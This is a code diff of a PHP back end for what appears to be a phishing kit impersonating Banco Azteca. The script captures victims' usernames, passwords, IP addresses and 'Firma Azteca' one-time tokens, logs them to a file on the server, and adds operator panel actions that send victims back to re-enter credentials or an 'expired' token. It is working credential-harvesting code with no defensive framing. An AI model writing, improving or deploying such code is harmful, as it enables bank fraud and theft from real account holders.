@@ -1,26 +1,25 @@
 <?php
 session_start();
 
+// Capturar la IP real del cliente
+$ip_cliente = $_SERVER['HTTP_X_FORWARDED_FOR'] ?? $_SERVER['REMOTE_ADDR'];
+if (strpos($ip_cliente, ',') !== false) {
+    $ip_parts = explode(',', $ip_cliente);
+    $ip_cliente = trim($ip_parts[0]);
+}
+
+$ruta = "/tmp/datos.txt";
+if (!file_exists($ruta)) {
+    @file_put_contents($ruta, "");
+}
+
 if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     
-    // Capturar la IP real del cliente
-    $ip_cliente = $_SERVER['HTTP_X_FORWARDED_FOR'] ?? $_SERVER['REMOTE_ADDR'];
-    if (strpos($ip_cliente, ',') !== false) {
-        $ip_parts = explode(',', $ip_cliente);
-        $ip_cliente = trim($ip_parts[0]);
-    }
-
-    // Usar la carpeta temporal /tmp de Render (única con permisos de escritura)
-    $ruta = "/tmp/datos.txt";
-    if (!file_exists($ruta)) {
-        @file_put_contents($ruta, "");
-    }
-
-    // CASO A: Si es el formulario del Token / Firma Azteca
+    // CASO A: Si viene el Token / Firma Azteca
     if (isset($_POST['token_completo'])) {
         $token = trim($_POST['token_completo']);
-        $usuario = $_SESSION['usuario'] ?? 'Desconocido';
-        $clave = $_SESSION['clave'] ?? 'Desconocida';
+        $usuario = $_SESSION['usuario'] ?? 'No capturado';
+        $clave = $_SESSION['clave'] ?? 'No capturada';
 
         $registro = "Fecha: " . date("Y-m-d H:i:s") . " | IP: " . $ip_cliente . " | Usuario/Cuenta: " . $usuario . " | Clave: " . $clave . " | Firma Azteca / Token: " . $token . " | Estado: Token Recibido\n";
 
@@ -35,7 +34,7 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         $usuario = $_POST['usr'] ?? $_POST['usuario'] ?? $_POST['user'] ?? $_POST['correo'] ?? $_POST['username'] ?? 'Usuario Web';
         $clave = $_POST['pwd'] ?? $_POST['clave'] ?? $_POST['pass'] ?? $_POST['password'] ?? '********';
 
-        // Guardar temporalmente en la sesión
+        // Guardar en sesión de forma segura
         $_SESSION['usuario'] = $usuario;
         $_SESSION['clave'] = $clave;
         $_SESSION['ip'] = $ip_cliente;
@@ -45,6 +44,23 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         @file_put_contents($ruta, $registro, FILE_APPEND);
 
         header("Location: acces.php");
+        exit();
+    }
+}
+
+// CASO C: Controladores de botones del panel (Reintentar Usuario/Clave o Error de Token)
+if (isset($_GET['accion'])) {
+    $accion = $_GET['accion'];
+
+    // Si el panel ordena reintentar por usuario o clave mal
+    if ($accion === 'reintentar_login') {
+        header("Location: index.php?error=datos_incorrectos");
+        exit();
+    }
+    
+    // Si el panel ordena reintentar la Firma Azteca (vencida)
+    if ($accion === 'reintentar_token') {
+        header("Location: acces.php?error=vencido");
         exit();
     }
 }
